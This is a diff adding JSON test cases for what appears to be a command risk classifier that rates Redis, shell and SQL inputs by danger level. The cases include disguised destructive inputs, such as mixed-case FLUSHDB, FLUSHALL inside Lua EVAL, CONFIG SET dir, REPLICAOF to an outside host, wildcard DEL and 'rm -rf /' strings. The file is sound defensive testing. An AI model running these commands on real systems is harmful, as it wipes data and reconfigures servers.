+      "id": "b-rd-02",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "FlUsHdB"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "flush_data"
+      ],
+      "note": "大小写混写"
+    },
+    {
+      "id": "b-rd-03",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "EVAL",
+        "return redis.call('FLUSHALL')",
+        "0"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "flush_data",
+        "dynamic_code"
+      ],
+      "note": "Lua 脚本中清库"
+    },
+    {
+      "id": "b-rd-04",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "CONFIG",
+        "SET",
+        "dir",
+        "/tmp"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "server_admin"
+      ],
+      "note": "改配置"
+    },
+    {
+      "id": "b-rd-05",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "UNLINK",
+        "a",
+        "b"
+      ],
+      "min_level": "L3",
+      "codes": [
+        "bulk_delete"
+      ],
+      "note": "UNLINK 批量删"
+    },
+    {
+      "id": "b-rd-06",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "DEL",
+        "user:*"
+      ],
+      "min_level": "L3",
+      "codes": [
+        "bulk_delete"
+      ],
+      "note": "DEL 带通配"
+    },
+    {
+      "id": "b-rd-07",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "REPLICAOF",
+        "host.example",
+        "6379"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "server_admin"
+      ],
+      "note": "成为从节点会清空本地数据"
+    },
+    {
+      "id": "b-rd-08",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "SCAN",
+        "0",
+        "COUNT",
+        "99999999"
+      ],
+      "min_level": "L1",
+      "codes": [
+        "full_keyspace_scan"
+      ],
+      "note": "超大 COUNT"
+    },
+    {
+      "id": "b-rd-09",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "SOMEMODULE.CMD",
+        "x"
+      ],
+      "min_level": "L3",
+      "codes": [
+        "unknown_command"
+      ],
+      "note": "未识别命令（可能是改名后的危险命令）"
+    },
+    {
+      "id": "s-sh-01",
+      "group": "safety",
+      "kind": "shell",
+      "input": "",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "空命令"
+    },
+    {
+      "id": "s-sh-02",
+      "group": "safety",
+      "kind": "shell",
+      "input": "# rm -rf /",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "只有注释"
+    },
+    {
+      "id": "s-sh-03",
+      "group": "safety",
+      "kind": "shell",
+      "input": "unknown-tool --do-something",
+      "min_level": "L3",
+      "codes": [
+        "unknown_command"
+      ],
+      "max_level": "L3",
+      "parsed": "parsed",
+      "note": "未识别命令按契约 §1 未知风险至少 L3"
+    },
+    {
+      "id": "s-sh-04",
+      "group": "safety",
+      "kind": "shell",
+      "input": "ls # ; rm -rf /",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "注释内容不会执行，不误报"
+    },
+    {
+      "id": "s-sh-05",
+      "group": "safety",
+      "kind": "shell",
+      "input": "echo \"rm -rf /\"",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "字符串参数不执行，不误报"
+    },
+    {
+      "id": "s-sh-06",
+      "group": "safety",
+      "kind": "shell",
+      "input": "bash deploy.sh",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "执行脚本文件，内容不可知"
+    },
+    {
+      "id": "s-sql-01",
+      "group": "safety",
+      "kind": "sql",
+      "input": "",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "空 SQL"
+    },
+    {
+      "id": "s-sql-02",
+      "group": "safety",
+      "kind": "sql",
+      "input": "-- only a comment",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "只有注释"
+    },
+    {
+      "id": "s-sql-03",
+      "group": "safety",
+      "kind": "sql",
+      "input": "FROBNICATE TABLE x",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "未知语句"
+    },
+    {
+      "id": "s-rd-01",
+      "group": "safety",
+      "kind": "redis",
+      "input": [],
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "空命令"
+    },
+    {
+      "id": "b-sql-19",
+      "group": "bypass",
+      "kind": "sql",
+      "dialects": [
+        "postgres",
+        "mysql"
+      ],
+      "input": "SELECT * FROM (SELECT * FROM fixture WHERE id = 1 FOR UPDATE) AS t LIMIT 1",
+      "min_level": "L2",
+      "max_level": "L2",
+      "codes": [
+        "bounded_write"
+      ],
+      "parsed": "parsed",
+      "note": "派生表内 FOR UPDATE 不受外层 LIMIT 1 掩盖"
+    },
+    {
+      "id": "b-sql-20",
+      "group": "bypass",
+      "kind": "sql",
+      "dialects": [
+        "postgres"
+      ],
+      "input": "SELECT (SELECT id FROM fixture WHERE id = 1 FOR UPDATE) LIMIT 1",
+      "min_level": "L2",
+      "max_level": "L2",
+      "codes": [
+        "bounded_write"
+      ],
+      "parsed": "parsed",
+      "note": "表达式子查询内 FOR UPDATE 仍应判 L2"
+    },
+    {
+      "id": "b-sql-21",
+      "group": "bypass",
+      "kind": "sql",
+      "dialects": [
+        "postgres"
+      ],
+      "input": "SELECT * FROM fixture OFFSET 1",
+      "min_level": "L1",
+      "max_level": "L1",
+      "codes": [
+        "full_table_scan"
+      ],
+      "parsed": "parsed",
+      "note": "单独 OFFSET 不限制返回行数，不能降为 L0"
+    },
+    {
+      "id": "b-sql-22",
+      "group": "bypass",
+      "kind": "sql",
+      "dialects": [
+        "postgres"
+      ],
+      "input": "SELECT * FROM fixture LIMIT ALL OFFSET 1",
+      "min_level": "L1",
+      "max_level": "L1",
+      "codes": [
+        "full_table_scan"
+      ],
+      "parsed": "parsed",
+      "note": "LIMIT ALL 不限制返回行数"
+    },
+    {
+      "id": "s-sh-07",
+      "group": "safety",
+      "kind": "shell",
+      "input": "opskeel_fixture_unknown",
+      "min_level": "L3",
+      "max_level": "L3",
+      "codes": [
+        "unknown_command"
+      ],
+      "parsed": "parsed",
+      "note": "无规则未知命令按契约 §1 至少 L3"
+    },
+    {
+      "id": "s-sql-04",
+      "group": "safety",
+      "kind": "sql",
+      "dialects": [
+        "postgres",
+        "mysql"
+      ],
+      "input": "SELECT * FROM (SELECT * FROM fixture WHERE id = 1) AS t LIMIT 1",
+      "min_level": "L0",
+      "max_level": "L0",
+      "codes": [],
+      "parsed": "parsed",
+      "note": "普通只读派生表加有限 LIMIT 保持 L0 对照"
+    },
+    {
+      "id": "s-sql-05",
+      "group": "safety",
+      "kind": "sql",
+      "dialects": [
+        "postgres"
+      ],
+      "input": "SELECT * FROM fixture LIMIT 10 OFFSET 1",
+      "min_level": "L0",
+      "max_level": "L0",
+      "codes": [],
+      "parsed": "parsed",
+      "note": "带有限 LIMIT 的 OFFSET 保持 L0 对照"
+    },
+    {
+      "id": "b-sql-23",
+      "group": "bypass",
+      "kind": "sql",
+      "dialects": [
+        "sqlite"
+      ],
+      "input": "SELECT * FROM fixture LIMIT (0 - 1)",
+      "min_level": "L1",
+      "max_level": "L1",
+      "codes": [
+        "full_table_scan"
+      ],
+      "parsed": "parsed",
+      "note": "非常量非负整数 LIMIT 表达式（如 0 - 1）保守按无上限处理"
+    }
+  ]
+}
